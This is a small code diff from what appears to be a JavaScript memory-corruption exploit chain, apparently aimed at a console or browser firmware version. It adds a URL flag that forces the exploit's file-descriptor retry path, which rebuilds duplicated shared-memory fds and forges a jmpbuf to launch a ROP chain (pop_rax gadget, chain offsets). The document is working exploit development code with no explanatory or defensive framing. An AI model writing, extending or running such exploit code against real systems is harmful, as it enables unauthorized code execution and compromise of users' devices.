@@ -19,6 +19,7 @@ function p12_query_ms(name, fallback) {
 // Safe defaults matching v1.0.6: 1 ms waits everywhere (no 0 ms / 2 ms fast
 // tuning). Fast values caused intermittent failures (P12FD_ENTRY_MISS,
 // P12FD_PIPE_BUF_FAIL / P12FD_PIPE_FP_BAD) even on 14.23; URL overrides remain.
+const P12FD_FORCE_RETRY = /(?:\?|&)(?:p12fdretry|forceretry)=1\b/.test(P12_QUERY);
 const P12_WAIT_MS = p12_query_ms('wait', 2);
 const P12_WAIT_NS = P12_WAIT_MS * 1000000;
 const P12_GPU_COPY_WAIT_MS = p12_query_ms('copywait', 2);
@@ -3533,7 +3534,7 @@ return;
     let p12fdMaxK = 6;
     let p12fdMaxFd = 0x83c;
     const p12fdPayCount = () => p12fdAll.reduce((n, s) => n + (s.pays > 0 ? 1 : 0), 0);
-    if (p12fdPayCount() === 0) {
+    if (p12fdPayCount() === 0 || P12FD_FORCE_RETRY) {
       probePre('p12fd-retry1-start');
       p12fdBuildDup(450, p12_shm_fd);
       forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
